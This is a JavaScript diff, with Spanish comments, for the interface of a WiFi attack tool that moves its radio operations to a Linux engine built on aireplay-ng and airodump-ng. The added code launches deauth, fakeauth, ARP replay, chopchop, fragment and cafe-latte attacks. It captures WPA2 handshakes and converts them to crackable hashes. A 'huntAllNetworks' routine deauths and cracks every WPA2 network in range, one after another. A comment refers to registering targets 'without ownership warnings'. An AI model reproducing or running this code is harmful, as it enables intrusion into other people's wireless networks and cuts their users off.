-    log('[cazador-aic] detenido solicitado: el intento en curso terminará solo (la captura AIC ya lanzada no se puede matar desde JS) y no habrá más intentos.', 'warn');
-  }
-  window._simpleStop = true;
-  window._autoStop = true;
-  log('Detener solicitado por el usuario.', 'warn');
-  if ($('simple-stage')) $('simple-stage').textContent = 'Deteniendo…';
-  try { await window.__invoke('crack_plan_cancel'); } catch {}
-  // 1.0.107: resolver al instante cualquier espera de crack en curso
-  // (auto-crack/etapa 5) para que Detener nunca quede colgado de un evento.
-  try { if (window._resolveAttackWaiters) window._resolveAttackWaiters(); } catch (e) {}
-  try { await window.__invoke('aic_wps_cancel'); } catch {}
-  try { if (currentAttackId) await window.cancelCurrentAttack(); } catch {}
-  // native_capture es síncrona (~60s) y no cancelable; el cierre se normaliza al terminar el paso.
-};
-
-// El gatillo EAPOL (dos antenas) se eliminó por completo en 1.0.12: UI, JS y
-// backend (wpa2_trigger.rs + comandos). El flujo de ataque no lo usaba.
-
-// ── E0-16: Plan de candidatas (ultra simple) ───────────────────────────
-function ultraFillFromTarget() {
-  const bssid = (getSelectedBssid && getSelectedBssid()) || valOrEmpty(($('attack-bssid') || {}).value) || '';
-  const opt = $('attack-bssid')?.options[$('attack-bssid')?.selectedIndex]?.text || '';
-  const ssid = (window._profile && window._profile.ssid) || opt.split('·')[0]?.trim() || '';
-  if (bssid && !$('ultra-bssid').value) $('ultra-bssid').value = bssid;
-  if (ssid && !$('ultra-ssid').value) $('ultra-ssid').value = ssid;
-  // Hereda el hash generado por el paso C / conversión si existe
-  const conv = valOrEmpty(($('convert-native-pcap') || {}).value);
-  if (conv && !$('ultra-hash').value) {
-    const base = conv.replace(/\.pcapng?$/i, '');
-    if (base && base !== conv) $('ultra-hash').value = base + '.22000';
-  }
-  const chash = valOrEmpty(($('crackx-hash') || {}).value) || valOrEmpty(($('crack-hash') || {}).value);
-  if (chash && !$('ultra-hash').value) $('ultra-hash').value = chash;
-}
 
 window.ultraPlanPreview = async function () {
   ultraFillFromTarget();
@@ -7448,55 +5909,23 @@ window.usbRawHandshake = async function () {
 };
 
 window.doAicWpsScan = async function () {
-  if (!claimAttack('aic_wps_scan')) return false;
-  showProgress(true);
-  updateProgress(10, 'WPS por RX real AIC8800D80…');
-  renderWashRows(null);
-  try {
-    // Frecuencias reales del último scan; si no hay, hacer scan_wifi real.
-    let nets = Array.isArray(lastNets) ? [...lastNets] : [];
-    if (!nets.length && window.__invoke) {
-      const scan = await window.__invoke('scan_wifi');
-      nets = (scan && scan.networks) || [];
-    }
-    const freqs = [...new Set(nets
-      .map(n => (window.channelToFreqMhz ? window.channelToFreqMhz(parseInt(n.channel, 10) || 0) : 0))
-      .filter(f => typeof f === 'number' && f > 0))].join(',');
-    if (!freqs) { log('AIC WPS: no hay canales reales en scan; escanea redes primero.', 'warn'); return false; }
-    const entries = await window.__invoke('aic_wps_scan', { freqs });
-    const list = Array.isArray(entries) ? entries : [];
-    mergeWpsEntries(list);
-    const unlocked = list.filter(e => e.wps_version && !e.wps_locked).length;
-    const pinCount = list.filter(e => { const d = wpsDetail(e); return d.hasPin && !e.wps_locked; }).length;
-    log('AIC WPS: ' + list.length + ' router(s); ' + unlocked + ' abierta(s)'
-      + (pinCount ? '; ' + pinCount + ' con PIN (etiqueta/teclado/pantalla)' : '')
-      + '; locked/abierta por WPS IE real.', list.length ? 'ok' : 'warn');
-    list.forEach(e => {
-      const d = wpsDetail(e);
-      const w = 'WPS ' + (e.wps_version || '?') + (d.methods ? ' · ' + d.methods : '')
-        + (d.state ? ' · ' + d.state : '') + (e.wps_locked ? ' · LOCKED' : '');
-      log(' ' + e.bssid + ' CH' + (e.channel || '?') + ' ' + w + ' ' + (e.essid || ''), e.wps_locked ? 'warn' : 'info');
-    });
-    flowResult(list.length ? `WPS AIC: ${list.length} red(es)${unlocked ? ` · ${unlocked} abierta(s)` : ' · todas con bloqueo'}${pinCount ? ` · ${pinCount} con PIN` : ''}` : 'AIC WPS: no se vieron IEs WPS en los canales reales del scan.');
-    return list;
-  } catch (e) {
-    log('AIC WPS ERROR: ' + e, 'error');
-    renderWashRows([]);
-    return false;
-  } finally {
-    if (currentAttackId === 'aic_wps_scan') currentAttackId = null;
-    showProgress(false);
-    setAttackRunning(false);
-  }
+  return window.doWpsScanAny();
 };
 
 window.doWpsScanAny = async function () {
   try {
-    const rep = await window.__invoke('detect_adapters');
-    const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
-    if (window.uifipillIsAic(roles.any)) return await window.doAicWpsScan();
-  } catch (e) { log('WPS adapters: ' + e, 'warn'); }
-  return await window.doWashScan();
+    const r = await window.__invoke('linux_wps_scan', { seconds: 30 });
+    if (r && r.output) log(r.output, 'ok');
+    if (r && r.message) log('[linux] ' + r.message, r.success ? 'ok' : 'warn');
+    const list = (r && r.wps) || [];
+    mergeWpsEntries(list);
+    log(`WPS Linux: ${list.length} red(s) WPS`, list.length ? 'ok' : 'warn');
+    flowResult(`WPS Linux: ${list.length} red(s) WPS detectada(s).`);
+    return !!(r && r.success);
+  } catch (e) {
+    log('[WPS Linux] ERROR: ' + e, 'error');
+    return false;
+  }
 };
 
 // ── Registro central de objetivo antes de TX (sin avisos de propiedad) ────────
@@ -7608,8 +6037,23 @@ async function d19ConfirmUntargeted(cmd, label = cmd) {
 function installD19InvokeGuard() {
   const original = window.__invoke;
   if (!original || original.__d19AttackGuard) return;
+  const WINDOWS_RF_COMMANDS = new Set([
+    'scan_wifi', 'scan_airodump_bg', 'pmkid_capture_bg', 'capture_handshake_bg',
+    'pmkid_capture', 'capture_handshake', 'native_capture',
+    'activate_monitor', 'restore_managed', 'set_monitor_channel', 'monitor_status',
+    'set_monitor_mode', 'set_managed_mode', 'detect_adapters', 'check_injection_capability',
+    'wifi_reset_admin', 'aic_vendor_restore', 'aic_soft_reset', 'wash_scan',
+    'wps_pbc_attack_bg', 'wps_pin_bruteforce', 'wps_pbc_attack', 'wps_pixiedust',
+    'wps_bruteforce_reaver', 'wps_aic_binding_state',
+    'deauth_inject', 'disassoc_inject', 'arp_replay_inject', 'beacon_flood',
+    'chopchop_inject', 'rogue_ap', 'injection_test', 'fakeauth_inject',
+    'cafe_latte_attack', 'fragment_inject', 'interactive_inject',
+  ]);
   async function guardedInvoke(cmd, args = {}, ...rest) {
     const name = String(cmd || '');
+    if (WINDOWS_RF_COMMANDS.has(name) || name.startsWith('usb_raw_') || name.startsWith('aic_')) {
+      throw new Error('[blocked] Ruta Windows retirada: usa el motor Linux.');
+    }
     const a = args || {};
     if (D19_TARGETED_TX_COMMANDS.has(name)) {
       const t = d19CommandTarget(name, a);
@@ -7638,3 +6082,347 @@ function installD19InvokeGuard() {
 installD19InvokeGuard();
 
 _restorePersistedLogs();
+
+
+(function () {
+  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+  const validMac = (m) => /^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$/.test(String(m || ''));
+
+  window.linuxEngineStatus = async function () {
+    try {
+      const r = await window.__invoke('linux_engine_status');
+      const line = $('linux-engine-status') || $('hw-cap-line');
+      if (line) line.textContent = 'Motor Linux: ' + (r && r.ready ? 'OK' : 'ERROR') + ' — ' + (r && r.message ? r.message : '');
+      log('[linux] ' + ((r && r.message) || 'sin respuesta'), r && r.ready ? 'ok' : 'warn');
+      return r;
+    } catch (e) {
+      log('[linux] estado: ' + e, 'error');
+      return null;
+    }
+  };
+
+  window.linuxCaptureTarget = async function () {
+    if (window._simpleOrchestrating) { log('Espera a que termine el ataque actual.', 'warn'); return false; }
+    const bssid = String((typeof getSelectedBssid === 'function' ? getSelectedBssid() : '') || '').trim();
+    const ssid = String((typeof targetSsid === 'function' ? targetSsid() : '') || '').trim();
+    const ch = Number((typeof selectedChannel === 'function' ? selectedChannel() : 0) || 0) || 0;
+    if (!bssid || !ch) { log('Selecciona una red con canal antes de capturar.', 'warn'); return false; }
+    if (window._simpleStop) { log('Ataque cancelado.', 'warn'); return false; }
+    log(`[captura] (Linux) ${ssid || bssid} CH${ch} 60s + deauth…`, 'warn');
+    showProgress(true);
+    updateProgress && updateProgress(10, 'Capturando handshake (Linux)…');
+    setAttackRunning(true, 'Captura Linux…');
+    try {
+      const cap = await window.__invoke('linux_capture_pcap', {
+        bssid, channel: ch, seconds: 60, deauthCount: 10, client: null,
+      });
+      if (!cap || !cap.success || !cap.pcap_path) throw new Error((cap && cap.message) || 'Captura Linux sin pcap');
+      log('[captura] pcap: ' + cap.pcap_path, 'ok');
+      updateProgress && updateProgress(55, 'Convirtiendo a .22000…');
+      const conv = await window.__invoke('pcap_to_22000', {
+        pcapPath: cap.pcap_path, outPath: null, ssid: ssid || null, bssid,
+      });
+      if (!conv || !conv.output_file || Number(conv.hashes || 0) <= 0) {
+        throw new Error((conv && conv.message) || 'Sin hashes en la captura');
+      }
+      const inp = $('convert-native-pcap'); if (inp) inp.value = conv.output_file;
+      const uh = $('ultra-hash'); if (uh) uh.value = conv.output_file;
+      log(`[captura] ${conv.hashes} hash(es) → ${conv.output_file}`, 'ok');
+      flowResult(`Captura Linux OK\n${conv.hashes} hash(es)\n${conv.output_file}`);
+      updateProgress && updateProgress(100, 'Captura/convertir OK');
+      return true;
+    } catch (e) {
+      log('[captura] ERROR: ' + e, 'error');
+      if (typeof setAttackResultBanner === 'function') setAttackResultBanner('err', 'Error: ' + e);
+      return false;
+    } finally {
+      setAttackRunning(false);
+      showProgress(false);
+    }
+  };
+
+  window.linuxAirplay = async function (opts) {
+    const mode = String(opts.mode || '');
+    const bssid = String(opts.bssid || (typeof getSelectedBssid === 'function' ? getSelectedBssid() : '') || '').trim();
+    const ch = Number(opts.channel || (typeof selectedChannel === 'function' ? selectedChannel() : 0) || 0) || 0;
+    if (!['deauth', 'disassoc', 'fakeauth', 'arp_replay', 'chopchop', 'fragment', 'cafe-latte', 'injection_test'].includes(mode)) {
+      log(`[airplay] modo no soportado: ${mode}`, 'error');
+      return false;
+    }
+    if (mode !== 'injection_test' && !bssid) { log('Selecciona un BSSID objetivo.', 'warn'); return false; }
+    if (mode !== 'injection_test' && !validMac(bssid)) { log('BSSID inválido.', 'warn'); return false; }
+    if (mode !== 'injection_test' && !ch) { log('Selecciona un canal objetivo.', 'warn'); return false; }
+    log(`>>> aireplay-ng ${mode} ${bssid || '(test)'} CH${ch || '?'}…`, 'warn');
+    showProgress(true);
+    setAttackRunning(true, `aireplay-ng ${mode}…`);
+    try {
+      const r = await window.__invoke('linux_airplay', {
+        mode, bssid: bssid || undefined, client: opts.client || undefined,
+        count: opts.count, sourceMac: opts.sourceMac || undefined, channel: ch || undefined,
+      });
+      if (r && r.output) log(r.output, 'ok');
+      if (r && r.message) log('[linux-airplay] ' + r.message, r && r.success ? 'ok' : 'warn');
+      return !!(r && r.success);
+    } catch (e) {
+      log('[linux-airplay] ERROR: ' + e, 'error');
+      return false;
+    } finally {
+      setAttackRunning(false);
+      showProgress(false);
+    }
+  };
+
+  window.doDeauth = async function () {
+    const bssid = valOrEmpty($('deauth-bssid').value);
+    const client = valOrEmpty($('deauth-client').value) || undefined;
+    const cnt = valOrEmpty($('deauth-count').value) || '10';
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    log(`Deauth Linux: AP=${bssid} client=${client || 'broadcast'} cnt=${cnt}`, 'warn');
+    return window.linuxAirplay({ mode: 'deauth', bssid, client, count: parseInt(cnt, 10) || 10 });
+  };
+
+  window.doDisassoc = async function () {
+    const bssid = valOrEmpty($('deauth-bssid').value);
+    const client = valOrEmpty($('deauth-client').value) || undefined;
+    const cnt = valOrEmpty($('deauth-count').value) || '5';
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    log(`Disassoc Linux: AP=${bssid} client=${client || 'broadcast'} cnt=${cnt}`, 'warn');
+    return window.linuxAirplay({ mode: 'disassoc', bssid, client, count: parseInt(cnt, 10) || 5 });
+  };
+
+  window.doArpreply = async function () {
+    const bssid = valOrEmpty($('arpreply-bssid').value);
+    const mac = valOrEmpty($('arpreply-mac').value) || undefined;
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    log(`ARP Replay Linux: AP=${bssid} mac=${mac || 'interfaz'}`, 'warn');
+    return window.linuxAirplay({ mode: 'arp_replay', bssid, sourceMac: mac });
+  };
+
+  window.doChopChop = async function () {
+    const bssid = valOrEmpty($('chopchop-bssid').value);
+    const srcMac = valOrEmpty($('chopchop-mac').value) || undefined;
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    log(`ChopChop Linux: AP=${bssid} src=${srcMac || 'interfaz'}`, 'warn');
+    return window.linuxAirplay({ mode: 'chopchop', bssid, sourceMac: srcMac });
+  };
+
+  window.doFragment = async function () {
+    const bssid = valOrEmpty($('fragment-bssid').value);
+    const srcMac = valOrEmpty($('fragment-mac').value) || undefined;
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    log(`Fragment Linux: AP=${bssid} src=${srcMac || 'interfaz'}`, 'warn');
+    return window.linuxAirplay({ mode: 'fragment', bssid, sourceMac: srcMac });
+  };
+
+  window.doCafeLatte = async function () {
+    const bssid = valOrEmpty($('latte-bssid').value);
+    const mac = valOrEmpty($('latte-mac').value) || undefined;
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    if (!mac) { log('Cafe-latte requiere el MAC del cliente objetivo.', 'warn'); return; }
+    log(`Cafe-latte Linux: AP=${bssid} client=${mac}`, 'warn');
+    return window.linuxAirplay({ mode: 'cafe-latte', bssid, client: mac });
+  };
+
+  window.doFakeauth = async function () {
+    const bssid = valOrEmpty($('fakeauth-bssid').value);
+    const mac = valOrEmpty($('fakeauth-mac').value) || undefined;
+    if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
+    if (!mac) { log('Fakeauth requiere la MAC origen.', 'warn'); return; }
+    log(`Fakeauth Linux: AP=${bssid} mac=${mac}`, 'warn');
+    return window.linuxAirplay({ mode: 'fakeauth', bssid, sourceMac: mac, count: 1 });
+  };
+
+  window.injectionTest = async function () {
+    log('Injection test Linux (aireplay-ng --test)…', 'warn');
+    return window.linuxAirplay({ mode: 'injection_test' });
+  };
+
+  window.doInteractive = async function () {
+    log('Inyección interactiva: no disponible en el motor Linux (requiere consola/TTY).', 'warn');
+    return false;
+  };
+
+  window.doBeaconFlood = async function () {
+    log('Beacon Flood con airbase-ng/mdk3: no implementado en Linux en esta build. No se simula.', 'warn');
+    return false;
+  };
+
+  window.doRogueAp = async function () {
+    log('Evil Twin con airbase-ng: no implementado en Linux en esta build. No se simula.', 'warn');
+    return false;
+  };
+
+  window.doWpsPbc = async function () {
+    log('WPS PBC: reaver Linux no soporta PBC y bully no está instalado. Usa wash/detección o PIN. No se simula.', 'warn');
+    return false;
+  };
+
+  window.doAirodumpScan = async function () {
+    const chRaw = valOrEmpty($('airodump-chan').value);
+    const ch = chRaw ? parseInt(chRaw, 10) : 0;
+    const dur = valOrEmpty($('airodump-dur').value) ? parseInt($('airodump-dur').value, 10) : 60;
+    log(`airodump Linux: ch=${ch || 'todos'} dur=${dur}s`, 'info');
+    if (!claimAttack('airodump_scan')) return false;
+    showProgress(true);
+    updateProgress(10, 'Escaneando clientes (Linux/airodump-ng)…');
+    try {
+      const r = await window.__invoke('linux_clients_scan', { channel: ch || 0, seconds: dur });
+      if (r && r.output) log(r.output, 'ok');
+      if (r && r.message) log('[linux] ' + r.message, r.success ? 'ok' : 'warn');
+      const clients = (r && r.clients) || [];
+      if (clients.length) {
+        flowResult(`${clients.length} cliente(s) Linux\n` + clients.map(c => `${c.mac} @ ${c.bssid} (${c.frames} frames)`).join('\n'));
+      }
+      return !!(r && r.success);
+    } catch (e) {
+      log('[airodump-linux] ERROR: ' + e, 'error');
+      return false;
+    } finally {
+      showProgress(false);
+      setAttackRunning(false);
+    }
+  };
+
+  window.startAicHunter = function (bssid, ssid, channel) {
+    if (!bssid) return false;
+    log('[cazador] AIC Windows retirado: arrancando cazador Linux.', 'warn');
+    startHunterAuthorized(bssid, ssid, channel);
+    return true;
+  };
+
+  window.runAicHandshake = async function () {
+    log('[cazador] Ruta AIC Windows retirada: usa el motor Linux.', 'warn');
+    return { success: false, message: 'Ruta Windows retirada; usa el motor Linux.', hash_count: 0, cracked: null };
+  };
+
+  window._ensureAdapterForAttack = async function () {
+    try {
+      const r = await window.__invoke('linux_engine_status');
+      return {
+        ready: !!(r && r.ready),
+        adapters: [],
+        roles: { monitor: null, any: null },
+        message: (r && r.message) || '',
+      };
+    } catch (e) {
+      return { ready: false, adapters: [], roles: { monitor: null, any: null }, message: String(e) };
+    }
+  };
+
+  window.applyHardwareGates = async function () {
+    if (window._hwGatesDone) return;
+    window._hwGatesDone = true;
+    const line = $('hw-cap-line');
+    try {
+      const r = await window.__invoke('linux_engine_status');
+      if (line) {
+        line.classList.remove('ok', 'no');
+        if (r && r.ready) {
+          line.classList.add('ok');
+          line.innerHTML = '<b>Motor Linux:</b> ✅ operativo · ifaces: ' + esc(((r.interfaces || []).join(', ') || '—')) +
+            '. RF solo Linux (WSL2); Windows solo control/crack.';
+        } else {
+          line.classList.add('no');
+          line.innerHTML = '<b>Motor Linux:</b> ⚠️ ' + esc((r && r.message) || 'no disponible');
+        }
+      }
+      log('Hardware Linux: ' + ((r && r.message) || ''), r && r.ready ? 'ok' : 'warn');
+    } catch (e) {
+      if (line) {
+        line.classList.remove('ok', 'no');
+        line.classList.add('no');
+        line.innerHTML = '<b>Motor Linux:</b> ⚠️ error: ' + esc(String(e));
+      }
+      log('Hardware Linux error: ' + e, 'error');
+    }
+  };
+
+  window.maybeStartAutoHunt = async function (bssid, ssid, channel) {
+    if (!window._autoHunt || !bssid) return false;
+    if (window._simpleOrchestrating) {
+      log('[auto-caza] ataque simple en curso; no se lanza bucle Linux para no solapar TX.', 'info');
+      return false;
+    }
+    if (window._hunterActive) return false;
+    startHunterAuthorized(bssid, ssid, channel);
+    return true;
+  };
+
+  window._linuxHunterCycle = async function (gen) {
+    if (!window._hunterActive || window._hunterRunning || !window._hunterTarget) return;
+    if (gen == null) gen = window._hunterGen;
+    if (gen !== window._hunterGen) return;
+    window._hunterRunning = true;
+    const t = window._hunterTarget;
+    const cy = ++window._hunterCycle;
+    const stale = () => gen !== window._hunterGen || !window._hunterActive;
+    try {
+      log(`[cazador] ciclo ${cy}: Linux deauth+captura ${t.bssid} CH${t.channel}…`, 'info');
+      const r = await window.deauthBurst({
+        bssid: t.bssid, ssid: t.ssid, channel: t.channel, _hunter: true,
+        sustained: true, watch_secs: 90, clientMac: null,
+      });
+      if (stale()) return;
+      if (r && r.success) {
+        window._hunterStats.eapol++;
+        log(`[cazador] ⚡ ciclo ${cy}: ${r.hashes} hash(es) → ${r.output_file}`, 'ok');
+        hunterStatus('⚡ capturado');
+        pauseHunterForAttack();
+        await autoCrackHandshake(r.output_file, t.ssid, t.bssid);
+        return;
+      }
+      log(`[cazador] ciclo ${cy}: sin material (${r && r.message ? r.message : 'sin hash'}).`, 'warn');
+    } catch (e) {
+      log(`[cazador] error ciclo ${cy}: ${e}`, 'error');
+    } finally {
+      window._hunterRunning = false;
+      if (gen === window._hunterGen && window._hunterActive && !window._hunterStopRequested) {
+        window._hunterTimer = setTimeout(() => window._linuxHunterCycle(gen), 15000);
+      }
+    }
+  };
+
+  window.huntAllNetworks = async function () {
+    if (window._huntAllRunning) { log('[cazador-masivo] ya hay una pasada en curso.', 'warn'); return { ok: false }; }
+    if (window._simpleOrchestrating) { log('[cazador-masivo] hay un ataque en curso; se omite.', 'warn'); return { ok: false }; }
+    window._huntAllRunning = true;
+    window._huntAllStop = false;
+    try {
+      const r = await window.__invoke('linux_scan_networks');
+      const all = ((r && r.networks) || []).filter(n => n && n.bssid && /WPA2|WPA/i.test(n.security || '') && Number(n.channel) > 0);
+      log(`[cazador-masivo] ${all.length} redes WPA2 del scan Linux.`, 'info');
+      let ok = 0, fail = 0;
+      for (const n of all) {
+        if (window._huntAllStop || window._simpleStop) { log('[cazador-masivo] detenido por el usuario.', 'warn'); break; }
+        try {
+          if (!(n.ssid && n.channel)) { fail++; log(`[cazador-masivo] ${n.bssid}: sin SSID/canal utilizable.`, 'warn'); continue; }
+          log(`[cazador-masivo] ${n.ssid} CH${n.channel}: deauth+captura Linux…`, 'info');
+          const b = await window.deauthBurst({
+            bssid: n.bssid, ssid: n.ssid, channel: n.channel, _hunter: false,
+            sustained: false, watch_secs: 60, clientMac: null,
+          });
+          if (b && b.success) {
+            ok++;
+            log(`[cazador-masivo] ⚡ ${n.ssid}: ${b.hashes} hash(es) → ${b.output_file}`, 'ok');
+            await autoCrackHandshake(b.output_file, n.ssid, n.bssid);
+          } else {
+            fail++;
+            log(`[cazador-masivo] ${n.ssid}: sin material (${b && b.message ? b.message : 'sin hash'}).`, 'warn');
+          }
+        } catch (e) {
+          fail++;
+          log(`[cazador-masivo] ${n.ssid}: ${e}`, 'error');
+        }
+      }
+      log(`[cazador-masivo] FIN: ${ok} con material, ${fail} sin material.`, 'info');
+      return { ok: true, captured: ok, failed: fail, total: all.length };
+    } catch (e) {
+      log(`[cazador-masivo] ERROR: ${e}`, 'error');
+      return { ok: false, error: String(e) };
+    } finally {
+      window._huntAllRunning = false;
+    }
+  };
+
+  window.doCapture = window.linuxCaptureTarget;
+})();
